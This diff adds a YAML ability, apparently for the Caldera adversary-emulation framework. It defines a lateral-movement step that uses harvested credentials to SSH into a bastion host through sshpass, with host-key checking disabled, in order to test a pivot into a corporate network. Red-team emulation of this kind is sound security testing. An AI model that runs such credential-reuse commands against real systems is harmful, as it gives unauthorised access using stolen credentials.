@@ -1,0 +1,30 @@
+- requirements:
+  - module: plugins.stockpile.app.requirements.paw_provenance
+    relationship_match:
+    - source: bastion.user
+      edge: ''
+      target: ''
+  - module: plugins.stockpile.app.requirements.paw_provenance
+    relationship_match:
+    - source: bastion.password
+      edge: ''
+      target: ''
+  name: "BYOD Pivot - Authenticate to bastion"
+  description: >-
+    Validate the harvested corporate credentials against the bastion
+    SSH service on perimeter_net, confirming the pivot path into
+    corp_net is viable before crossing it.
+  tactic: lateral-movement
+  technique_id: T1078
+  technique_name: Valid Accounts
+  executors:
+  - cleanup: []
+    timeout: 60
+    platform: linux
+    name: sh
+    payloads: []
+    parsers: []
+    command: >-
+      sshpass -p #{bastion.password} ssh -o StrictHostKeyChecking=no -o
+      UserKnownHostsFile=/dev/null #{bastion.user}@bastion "hostname"
+  id: df1c3913-5fda-4fec-a70c-e9058f0581c5
